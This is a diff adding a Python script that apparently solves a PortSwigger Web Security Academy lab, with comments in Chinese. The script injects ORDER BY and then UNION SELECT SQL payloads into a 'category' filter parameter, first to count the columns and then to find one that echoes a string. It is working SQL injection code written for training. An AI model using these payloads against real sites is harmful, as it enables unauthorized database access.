@@ -1,0 +1,92 @@
+import requests
+import sys
+import urllib3
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+# 用 Burp 抓包再打开
+# proxies = {"http": "http://127.0.0.1:8080", "https": "http://127.0.0.1:8080"}
+proxies = None
+
+
+def find_columns(url, category, cookies=None):
+    target_url = url.rstrip("/") + "/filter"
+
+    for n in range(1, 20):
+        payload = f"{category}' order by {n}-- -"
+        print("[*]payload:", payload)
+
+        r = requests.get(
+            target_url,
+            params={"category": payload},
+            verify=False,
+            timeout=20,
+            proxies=proxies,
+            cookies=cookies
+        )
+        print(f"[*] order by {n} 状态码:", r.status_code)
+
+        if r.status_code != 200 or "Internal Server Error" in r.text:
+            return n - 1
+
+    return None
+
+
+def find_text_column_and_solve(url, category, cols, target, cookies=None):
+    target_url = url.rstrip("/") + "/filter"
+
+    for pos in range(cols):
+        values = ["null"] * cols
+        values[pos] = f"'{target}'"
+        payload = f"{category}' union select {','.join(values)}-- -"
+        print("[*]union payload:", payload)
+
+        r = requests.get(
+            target_url,
+            params={"category": payload},
+            verify=False,
+            timeout=20,
+            proxies=proxies,
+            cookies=cookies
+        )
+        print("[*] union 状态码:", r.status_code)
+
+        if r.status_code != 200 or "Internal Server Error" in r.text:
+            continue
+
+        if "widgetcontainer-lab-status is-solved" in r.text:
+            print("[+] 页面 is-solved，实验已 Solved。")
+            return True
+
+        main = r.text.split('<section class="maincontainer">')[-1]
+        if target in main:
+            print(f"[+] 目标字符串在第 {pos + 1} 列回显，实验已 Solved。")
+            return True
+
+    return False
+
+
+if __name__ == "__main__":
+    try:
+        base_url = sys.argv[1]
+        category = sys.argv[2]
+        target = sys.argv[3]
+        session = sys.argv[4] if len(sys.argv) > 4 else None
+    except IndexError:
+        print(f"[-]Usage:{sys.argv[0]} <url> <category> <target> [session]")
+        print(f"[-]Example:{sys.argv[0]} https://xxxx.web-security-academy.net Pets 2IWE9j")
+        sys.exit(1)
+
+    cookies = {"session": session} if session else None
+
+    cols = find_columns(base_url, category, cookies)
+
+    if cols:
+        print(f"[+]查询返回列数:{cols}")
+        if find_text_column_and_solve(base_url, category, cols, target, cookies):
+            print("[+] UNION SELECT 成功，实验已 Solved。")
+        else:
+            print("[-] 未找到可回显目标字符串的列。")
+    else:
+        print("[-]未测出列数。")
+        print("[-]未测出列数。")
